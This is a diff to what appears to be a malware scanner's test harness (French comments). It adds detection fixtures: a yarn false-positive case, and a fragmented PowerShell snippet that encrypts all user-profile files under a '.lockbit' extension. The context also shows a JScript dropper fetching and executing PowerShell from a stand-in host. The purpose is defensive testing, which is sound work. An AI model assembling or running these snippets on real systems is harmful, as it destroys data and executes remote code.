@@ -973,6 +973,16 @@ public static class CliTools
             "function install(){ return shell.spawn('powershell', ['-NoProfile', '-Command', hints.windows]); }\nmodule.exports = { install, Store };\n");
         Buffer("Commande PowerShell citée dans du JavaScript (VS Code)", editorBundle, "workbench.desktop.main.js", Clean, "Clean (faux positif corrigé)");
 
+        // Faux positif corrigé : l'outil yarn (extension C/C++ de VS Code) contient un générateur aléatoire « .nextBytes( »
+        // et la variable « env.CONTINUOUS_INTEGRATION », qui ressemblait à l'extension de rançongiciel « .conti ».
+        string yarnBundle = S("function rng(b){ var x = []; x.length = 8; b.next", "Bytes(x); return x; }\n",
+            "const ci = !!(env.CI || env.CON", "TINUOUS_INTEGRATION || env.BUILD_NUMBER); // travis ci, gitlab ci\n");
+        Buffer("Générateur aléatoire + variable d'intégration continue (yarn)", yarnBundle, "cli.js", Clean, "Clean (faux positif corrigé)");
+        string encryptor = S("$aes = [System.Security.Cryptography.Aes]::Create(); $e = $aes.Create", "Encryptor()\n",
+            "foreach ($f in Get-ChildItem $env:USERPROFILE -Recurse -File) { $d = $e.Transform", "FinalBlock([IO.File]::ReadAllBytes($f.FullName), 0, $f.Length)\n",
+            "[IO.File]::Write", "AllBytes($f.FullName + '.loc", "kbit', $d) }\n");
+        Buffer("Chiffre les fichiers sous une extension de rançongiciel", encryptor, "lock.ps1", Malicious, "Malicious");
+
         string jsDropper = S("var sh = new Active", "XObject(\"WScript.Sh", "ell\");\nsh.Run(\"powershell -c i",
             "ex ((New-Object Net.Web", "Client).Download", "String('http://exemple.invalid/a.ps1'))\", 0);");
         Buffer("Dropper JScript lançant PowerShell", jsDropper, "facture.js", AtLeastSuspicious, "Suspicious ou Malicious");
@@ -1295,6 +1305,8 @@ public static class CliTools
         HardeningTests.Run(engine, options, Truth);
         RuleHoldTests.Run(Truth);
         ScriptBrainTests.Run(engine, options, Truth);
+        DetectiveTests.Run(Truth);
+        PcMemoryTests.Run(Truth);
         FirewallTests.Run(Truth);
         FirewallTests.RunGuards(Truth);
         LaunchTests.RunOffline(Truth);
